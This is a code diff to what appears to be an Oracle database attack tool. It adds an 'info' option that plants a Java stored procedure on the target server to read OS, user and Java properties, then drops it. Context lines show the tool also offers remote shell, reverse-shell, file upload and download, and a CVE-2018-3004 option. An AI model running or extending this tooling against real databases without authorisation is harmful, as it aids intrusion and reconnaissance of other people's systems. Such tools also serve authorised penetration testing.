@@ -184,6 +184,25 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSDownloadFile" AS
 		self.SOURCE_DROP_DOWNLOAD_CLASS = "DROP JAVA SOURCE \"OSDownloadFile\""
 		self.SOURCE_DROP_DOWNLOAD_RAW = "DROP FUNCTION osdownload_raw"
 		self.SOURCE_DROP_DOWNLOAD_FUNCTION = "DROP FUNCTION osdownload"
+		# System information from java.lang.System properties (no OS command). Each property is read
+		# independently so one denied PropertyPermission does not abort the rest ("?" is shown).
+		self.SOURCE_INFO_CLASS = r"""
+CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSInfo" AS
+  public class OSInfo {
+	public static String get() {
+	  StringBuffer sb = new StringBuffer();
+	  String[] keys = {"os.name","os.version","os.arch","user.name","user.home","user.dir","java.version","java.home"};
+	  for (int i = 0; i < keys.length; i++) {
+		String v;
+		try { v = System.getProperty(keys[i]); } catch (Exception e) { v = "? (" + e.getMessage() + ")"; }
+		sb.append(keys[i] + " = " + (v == null ? "" : v) + "\n");
+	  }
+	  return sb.toString();
+	}
+  }"""
+		self.SOURCE_INFO_CREATE_FUNCTION = "CREATE OR REPLACE FUNCTION osinfo RETURN VARCHAR2 AS LANGUAGE JAVA NAME 'OSInfo.get () return java.lang.String';"
+		self.SOURCE_DROP_INFO_CLASS = "DROP JAVA SOURCE \"OSInfo\""
+		self.SOURCE_DROP_INFO_FUNCTION = "DROP FUNCTION osinfo"
 		self.LINUX_CMD_ERROR = 'No such file or directory'
 		self.JAVA_SESSION_CLEARED = "Java session state cleared"
 		
@@ -465,6 +484,59 @@ CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSDownloadFile" AS
 			self.args['print'].goodNews("Downloaded `{0}` ({1} bytes) from the {2} server to `{3}`".format(remotePath, len(content), self.args['server'], localPath))
 		return ok
 
+	def createClassAndFunctionToInfo(self):
+		'''
+		CREATE AND COMPILE the OSInfo JAVA CLASS and the function to call it
+		'''
+		logging.info("Create and compile the java class to get system information")
+		status = self.__execPLSQL__(self.SOURCE_INFO_CLASS)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create and compile the java class: {0}".format(self.cleanError(status)))
+			return status
+		status = self.__execPLSQL__(self.SOURCE_INFO_CREATE_FUNCTION)
+		if isinstance(status,Exception):
+			logging.info("Impossible to create function to call java: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def deleteClassAndFunctionToInfo(self):
+		'''
+		Delete the OSInfo JAVA CLASS and the created function
+		'''
+		logging.info("Delete the PL/SQL function and java class created for system information")
+		status = self.__execPLSQL__(self.SOURCE_DROP_INFO_FUNCTION)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the function: {0}".format(self.cleanError(status)))
+		status = self.__execPLSQL__(self.SOURCE_DROP_INFO_CLASS)
+		if isinstance(status,Exception):
+			logging.warning("Impossible to drop the class: {0}".format(self.cleanError(status)))
+			return status
+		return True
+
+	def getInfo(self, printResponse=True):
+		'''
+		Get system information (os.name, os.version, os.arch, user.name, user.home, user.dir,
+		java.version, java.home) from java.lang.System in a single output. No OS command is
+		executed (works on Windows and Linux). Returns the info string or an Exception.
+		'''
+		status = self.createClassAndFunctionToInfo()
+		if status != True:
+			self.args['print'].badNews("Impossible to use the JAVA library to get system information: {0}".format(str(status)))
+			return status
+		result = None
+		cursor = self.args['dbcon'].cursor()
+		try:
+			result = cursor.callfunc('osinfo', str, [])
+			if printResponse == True and result != None:
+				self.args['print'].printOSCmdOutput(result)
+		except Exception as e:
+			self.args['print'].badNews("Impossible to get system information: {0}".format(self.cleanError(e)))
+			result = e
+		finally:
+			cursor.close()
+		self.deleteClassAndFunctionToInfo()
+		return result
+
 	def __runOSCmd__ (self, cmd, printResponse=True, retryNb=1):
 		'''
 		Run a OS command
@@ -671,7 +743,7 @@ def runjavaModule(args):
 	Run the JAVA module
 	'''
 	status = True
-	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "upload", "download", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
+	if checkOptionsGivenByTheUser(args,["test-module", "shell", "reverse-shell", "exec", "ls", "upload", "download", "info", "create-file-CVE-2018-3004"]) == False : return EXIT_MISS_ARGUMENT
 	java = Java(args)
 	status = java.connection(stopIfError=True)
 	if args['test-module'] == True :
@@ -696,6 +768,10 @@ def runjavaModule(args):
 	if args['download'] != None:
 		args['print'].title("Download `{0}` from the {1} server to `{2}` (java.io)".format(args['download'][0],args['server'],args['download'][1]))
 		status = java.downloadFile(remotePath=args['download'][0], localPath=args['download'][1])
+	#Option 1e: show system information via java.lang.System (no OS command executed)
+	if args['info'] == True:
+		args['print'].title("Get system information from the {0} server (java.lang.System)".format(args['server']))
+		status = java.getInfo(printResponse=True)
 	#Option 2: shell
 	if args['shell'] == True:
 		args['print'].title("Try to give you a pseudo shell to the {0} server".format(args['server']))
